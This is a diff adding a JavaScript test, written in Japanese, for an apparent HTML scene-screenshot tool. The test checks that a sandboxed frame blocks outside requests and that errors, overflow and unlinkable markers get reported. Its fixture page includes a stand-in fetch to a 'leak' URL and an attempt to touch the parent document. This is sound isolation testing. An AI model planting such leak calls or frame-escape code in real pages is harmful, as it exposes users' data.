@@ -129,3 +129,40 @@ test('置き方の注意を数字で返し、写真を撮る', { skip: !browser 
     rmSync(dir, { recursive: true, force: true });
   }
 });
+
+test('HTML の図: 枠の中は外とつながらず、エラー・はみ出し・結べない印を言う', { skip: !browser && 'Chrome か Edge が無い', timeout: 90000 }, async () => {
+  const dir = mkdtempSync(join(tmpdir(), 'agentfindings-shot-page-'));
+  try {
+    writeFileSync(join(dir, 'explain.json'), JSON.stringify({
+      agentfindings: 'explain/1',
+      scenes: [{ title: 'HTML の場面', html: 'page.html' }],
+    }));
+    writeFileSync(join(dir, 'page.html'), `<!doctype html><html><head><base href="http://example.invalid/"></head><body>
+<div data-ref="no_such_function" style="width:120px">A</div>
+<div data-claim="c9" data-step="2">B</div>
+<div style="width:3000px">広すぎる</div>
+<img src="http://example.invalid/x.png">
+<script>
+  fetch('http://example.invalid/leak').catch(() => {});
+  const late = document.createElement('span');
+  late.setAttribute('data-ref', 'made_later');
+  late.textContent = 'later';
+  document.body.appendChild(late);
+  parent.document.title = 'x';
+</script></body></html>`);
+    const r = await shootExplain(dir, { steps: 'all', out: join(dir, 'shots') });
+    assert.deepEqual(r.errors, []);
+    assert.deepEqual(r.blockedRequests, [], '枠の中からの通信は、ブラウザに出る前に止まる');
+    assert.equal(r.shots.length, 2, 'data-step="2" で手順が 2 つ');
+    const [s1, s2] = r.shots;
+    assert.equal(s1.page, 'page.html');
+    assert.ok(s1.problems.some((p) => p.kind === 'script' && /HTML の中でエラー/.test(p.text)), '画面に触ろうとしたエラーを言う');
+    assert.ok(s1.problems.some((p) => p.kind === 'overflow' && /枠に収まらない/.test(p.text)), 'はみ出し');
+    assert.ok(s1.problems.some((p) => /「no_such_function」を図の関数に結べない/.test(p.text)), '結べない data-ref');
+    assert.ok(s1.problems.some((p) => /「made_later」は HTML に直接書かれていない/.test(p.text)), '後から作った要素は結ばない');
+    assert.ok(!s1.items.some((x) => x.claim === 'c9'), '手順 1 では data-step="2" の要素は出ていない');
+    assert.ok(s2.items.some((x) => x.claim === 'c9'), '手順 2 で出る');
+  } finally {
+    rmSync(dir, { recursive: true, force: true });
+  }
+});
